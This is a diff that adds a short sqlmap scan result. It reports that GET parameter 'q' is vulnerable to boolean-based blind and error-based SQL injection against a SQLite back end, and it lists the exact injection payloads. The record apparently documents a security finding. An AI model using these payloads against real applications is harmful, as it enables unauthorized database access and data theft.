@@ -1,0 +1,12 @@
+sqlmap identified the following injection point(s) with a total of 152 HTTP(s) requests:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=a%' AND 8235=8235 AND 'AJmo%'='AJmo
+
+    Type: error-based
+    Title: SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)
+    Payload: q=a%' AND 3783=JSON_EXTRACT(CHAR(123,125),CHAR(113,106,120,106,113)||(SELECT (CASE WHEN (3783=3783) THEN 1 ELSE 0 END))||CHAR(113,120,112,107,113)) AND 'qGcV%'='qGcV
+---
+back-end DBMS: SQLite
